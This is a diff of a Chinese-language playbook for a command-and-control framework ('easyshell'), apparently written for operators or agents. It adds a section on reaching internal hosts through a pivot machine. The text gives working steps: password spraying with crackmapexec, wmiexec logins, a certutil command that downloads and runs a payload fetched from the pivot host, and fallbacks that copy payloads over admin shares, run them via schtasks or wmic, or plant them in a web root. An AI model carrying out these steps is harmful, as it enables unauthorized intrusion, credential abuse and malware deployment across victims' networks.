@@ -35,7 +35,7 @@ fscan 之类），就别用 exec_cmd 拼一长串命令 —— 内存执行不�
 
 ```python
 # ✅ Windows 正斜杠
-path = 'C:/Users/[USER]/result.txt'
+path = 'C:/Users/Administrator/result.txt'
 # ❌ 反斜杠在 Python 字符串里易转义
 ```
 
@@ -91,16 +91,16 @@ PASSWORD_PATTERNS = [
 
 ```python
 easyshell_exec_cmd(uid, "ipconfig")
-# 假设网段 10.0.0.0/24
+# 假设网段 192.168.80.0/24
 
 easyshell_memory_exec(
     uid,
     "easyshell_plugins/tools/fscan.exe",
     "inline-bin",
-    "-h 10.0.0.0/24 -np -o C:/scan.txt",
+    "-h 192.168.80.0/24 -np -o C:/scan_80.txt",
 )
 # sleep 12s
-easyshell_read_file(uid, "C:/scan.txt")
+easyshell_read_file(uid, "C:/scan_80.txt")
 ```
 
 ### 方案 B：SOCKS5 + 本机扫
@@ -116,9 +116,45 @@ easyshell_stop_socks5(uid, 1080)
 ## 五、Phase 5: 密码喷洒 + 横向
 
 ```bash
-proxychains crackmapexec smb 10.0.0.0/24 -u users.txt -p pass.txt
-proxychains impacket-wmiexec 'admin:admin@10.0.0.148'
+proxychains crackmapexec smb 192.168.80.0/24 -u users.txt -p pass.txt
+proxychains impacket-wmiexec 'admin:pass@192.168.80.148'
 ```
+
+### 5.1 给「连不到 TeamServer」的内网机上线（级联投递，2026-12-13 定稿）
+
+拿到命令执行（webshell / RCE / wmiexec 回显）但目标只能到跳板机时，
+**不要** 取一键上线命令、**不要** 用 Web 投递 —— 那两条路的 URL 都指向 TeamServer，内网拉不到。
+一条调用就够：
+
+```python
+# 0) 可选：先看这台跳板机的网卡/端口候选（别凭记忆填 IP）
+easyshell_cascade_options(parent_uid="<跳板机uid>")
+
+# 1) 只读预检：父机/网卡/监听器/桥地址预览 + 不要做的事
+easyshell_cascade_plan(parent_uid="<跳板机uid>", child_host="192.168.80.148")
+
+# 2) 一条龙：建桥 + 开窗 + 父机反向隧道 + 生成投递命令
+#    （控制台同功能：监听管理 → 行内「级联投递」按钮，见 docs/cascade-delivery.md）
+easyshell_cascade_deliver(parent_uid="<跳板机uid>", os_name="windows", arch="amd64")
+
+# 3) 把返回的命令丢到子机命令通道执行（webshell / RCE 回显 / cmd）
+#    certutil -urlcache -split -f "http://<跳板机>:18080/file/w64?proxy=tcp://<跳板机>:10800" ...
+# 4) 复核：新会话 ParentUid = 跳板机
+easyshell_list_clients(online_only=True)
+easyshell_cascade_verify(uid="<新uid>", target="127.0.0.1:445")   # 验隧道
+```
+
+多级（三层及以上）逐级重复同一段：对上一级子机再调一次 `cascade_deliver`，
+桥端口被占就换端口或让它自动顺延；多网卡用 `relay_ip` 指定与子机同段的网卡。
+
+投递不通时的备选（按顺序，别同时上）：
+
+1. **管理共享**：`easyshell_upload_file` 传到跳板机 → 跳板机 `copy \\子机\C$\Windows\Temp\x.exe`
+   + `schtasks/wmic process call create`（要管理员凭据）；
+2. **隧道作业**：`easyshell_start_socks5(跳板机)` → 本机 psexec/wmiexec/scp 经代理直连子机；
+3. **落地页**：跳板机若跑着 Web（IIS/XAMPP），把载荷丢进站点根，子机 `certutil` 拉；
+4. 兜底 `easyshell_start_webdelivery(…, outbound_proxy=<桥地址>)` + 反向隧道把投递端口中继到跳板机。
+
 
 ---
 
